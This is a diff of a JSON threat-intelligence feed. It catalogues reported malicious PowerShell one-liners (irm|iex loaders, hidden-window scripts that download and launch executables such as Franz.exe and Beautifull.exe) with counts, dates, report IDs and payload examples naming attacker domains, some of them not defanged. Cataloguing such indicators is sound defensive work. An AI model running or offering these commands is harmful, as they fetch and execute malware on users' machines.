@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 80,
-    "ReportCount": 80,
-    "FirstSeen": "2026-11-26T03:39:17.631000+00:00",
+    "DistinctPayloadCount": 79,
+    "ReportCount": 79,
+    "FirstSeen": "2026-11-26T06:19:54.535000+00:00",
     "LastSeen": "2026-12-02T15:04:43.504000+00:00",
     "ReportIds": [
-      "cmwx071yw0c8v0omlp9z99b26",
       "cmwx5xlvf0dhd0omlllskz3uu",
       "cmwx9xrcu0dyy0omlur2m2nt0",
       "cmwxoyrm40fd70oml5xlrq4dq",
@@ -96,7 +95,6 @@
       "irm 'browse-gh-codes.beer/ed6b5f0f3118d9a0'|iex;",
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
       "irm 'browse-login[.]info/2b4f13a0ca6dcdfe'|iex;",
-      "irm 'browse-login[.]info/66a3105c05a5b069'|iex;",
       "irm 'browse-login[.]info/83ce1560fce0ed88'|iex;",
       "irm 'browse-login[.]info/b8ccba9641d429ee'|iex;",
       "irm 'browse-login[.]info/eaa84dd940b7e8af'|iex;",
@@ -172,13 +170,11 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 41,
-    "ReportCount": 41,
-    "FirstSeen": "2026-11-26T03:09:35.215000+00:00",
+    "DistinctPayloadCount": 39,
+    "ReportCount": 39,
+    "FirstSeen": "2026-11-26T15:13:11.099000+00:00",
     "LastSeen": "2026-11-29T17:38:57.424000+00:00",
     "ReportIds": [
-      "cmwwz4un60b1n0omlxioear0m",
-      "cmwwzg4sn0bf20oml6olafw5a",
       "cmwxozekr0ff00oml1mrfdppx",
       "cmwxpfxxr0fi30omlvtp74p8o",
       "cmwxzs7ov0fty0omll0s1pyq1",
@@ -250,13 +246,11 @@
       "(irm 'https://cfverification[.]com/8pchkbdes5/fd4210dc0b4e0cfe')|iex",
       "(irm 'https://cfverification[.]com/ben/5090c6de66164869')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/122c9ed39540c827')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/2fb4cc80d6c804e9')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/4af3ebdee69c4e0b')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/6a000d322fd3c724')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/d8c3e94f491383b9')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/Girya/210e4824f07bc460')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/c06143360118595d')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/3d1913df07e3f332')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/6e127be45e3ae0a7')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/96a5a2fe13040cc4')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/b7b870665eb09f18')|iex",
@@ -700,14 +694,10 @@
   {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 28,
-    "FirstSeen": "2026-11-26T03:16:37.060000+00:00",
+    "ReportCount": 24,
+    "FirstSeen": "2026-11-26T08:06:59.527000+00:00",
     "LastSeen": "2026-11-26T17:12:23.951000+00:00",
     "ReportIds": [
-      "cmwwzdw5g0bbh0omll7tl79gs",
-      "cmwwzfb210be50oml4tqjzwhi",
-      "cmwwzxhdm0bx10omlwpl054pt",
-      "cmwwzyajr0bxx0omlfwd0algn",
       "cmwx9rben0djs0omlp5yofdsa",
       "cmwx9re9m0dki0omll7q8r73h",
       "cmwx9s0aa0dld0omle3cn1892",
@@ -756,6 +746,23 @@
     ]
   },
   {
+    "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 5,
+    "FirstSeen": "2026-11-27T08:31:16.530000+00:00",
+    "LastSeen": "2026-12-03T03:09:12.132000+00:00",
+    "ReportIds": [
+      "cmwyq2eaq0i5q0omljvzkejxo",
+      "cmx42sqse0cf40omlkoxaiu2g",
+      "cmx43ytie0e0l0omlok1sk4lg",
+      "cmx5ylitv0aky0oml56q440ks",
+      "cmx6z7bhr0dnl0oml6ifg6cl5"
+    ],
+    "PayloadExamples": [
+      "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
+    ]
+  },
+  {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 5,
@@ -787,22 +794,6 @@
     ],
     "PayloadExamples": [
       "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
-    ]
-  },
-  {
-    "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 4,
-    "FirstSeen": "2026-11-27T08:31:16.530000+00:00",
-    "LastSeen": "2026-12-02T10:04:29.026000+00:00",
-    "ReportIds": [
-      "cmwyq2eaq0i5q0omljvzkejxo",
-      "cmx42sqse0cf40omlkoxaiu2g",
-      "cmx43ytie0e0l0omlok1sk4lg",
-      "cmx5ylitv0aky0oml56q440ks"
-    ],
-    "PayloadExamples": [
-      "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
     ]
   },
   {
